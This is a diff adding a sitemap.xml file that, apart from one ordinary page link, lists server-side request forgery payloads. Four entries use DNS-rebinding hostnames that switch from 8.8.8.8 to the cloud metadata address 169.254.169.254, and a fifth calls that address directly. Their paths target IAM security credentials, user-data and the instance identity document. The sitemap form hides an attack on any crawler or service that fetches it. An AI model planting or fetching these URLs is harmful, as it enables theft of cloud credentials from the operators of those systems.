@@ -1,0 +1,9 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<urlset xmlns="http://www.sitemaps.org/schemas/sitemap/0.9">
+  <url><loc>https://sureshkonda988.github.io/ctl.html</loc></url>
+  <url><loc>http://i105250a-make-8.8.8.8-rebindfor30safter2times-169.254.169.254-rr.1u.ms/latest/meta-data/iam/security-credentials/</loc></url>
+  <url><loc>http://i105250b-make-8.8.8.8-rebindfor30safter2times-169.254.169.254-rr.1u.ms/latest/meta-data/iam/security-credentials</loc></url>
+  <url><loc>http://i105250c-make-8.8.8.8-rebindfor30safter2times-169.254.169.254-rr.1u.ms/latest/user-data</loc></url>
+  <url><loc>http://i105250d-make-8.8.8.8-rebindfor30safter2times-169.254.169.254-rr.1u.ms/latest/dynamic/instance-identity/document</loc></url>
+  <url><loc>http://169.254.169.254/latest/meta-data/iam/security-credentials/</loc></url>
+</urlset>
